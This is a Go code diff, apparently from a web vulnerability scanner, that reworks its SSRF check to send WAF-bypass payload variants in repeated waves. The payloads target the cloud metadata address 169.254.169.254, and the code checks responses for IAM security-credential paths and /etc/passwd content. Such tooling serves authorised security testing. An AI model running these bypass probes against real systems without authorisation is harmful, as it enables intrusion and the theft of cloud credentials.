@@ -191,18 +191,22 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		}
 	}
 	if wafBlocked {
-		for _, av := range adaptiveWAFPayloads("ssrf", spec, token, "http://169.254.169.254/latest/meta-data/") {
-			st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, av, spec)
-			if st == http.StatusTooManyRequests {
-				rateLimited = true
-			}
-			hit := err == nil && firstDifferentialHit(baseBody, body, av, []string{"ami-", "instance-id", "iam/security-credentials", "root:x:0:0"}) != ""
-			probes = append(probes, ProbeResult{
-				Name: "ssrf_waf_bypass", Injected: av, Hit: hit,
-				Detail: verdictText(hit, "WAF 自适应 SSRF 变体命中内网/云元数据", "WAF SSRF 变体未命中"),
-			})
-			if hit {
-				return finalizeResultFlags(joinProbes("ssrf", token, probes, "WAF bypass SSRF confirmed"), wafBlocked, rateLimited)
+		maxWaves := maxWaveCount(spec.AdaptiveWAFWaves, 1)
+		seenSSRF := map[string]bool{}
+		for wave := 0; wave < maxWaves; wave++ {
+			for _, av := range adaptiveWAFPayloadsWave("ssrf", spec, token, "http://169.254.169.254/latest/meta-data/", wave, seenSSRF) {
+				st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, av, spec)
+				if st == http.StatusTooManyRequests {
+					rateLimited = true
+				}
+				hit := err == nil && firstDifferentialHit(baseBody, body, av, []string{"ami-", "instance-id", "iam/security-credentials", "root:x:0:0"}) != ""
+				probes = append(probes, ProbeResult{
+					Name: "ssrf_waf_bypass", Injected: av, Hit: hit,
+					Detail: verdictText(hit, "WAF 自适应 SSRF 变体命中内网/云元数据", "WAF SSRF 变体未命中"),
+				})
+				if hit {
+					return finalizeResultFlags(joinProbes("ssrf", token, probes, "WAF bypass SSRF confirmed"), wafBlocked, rateLimited)
+				}
 			}
 		}
 	}
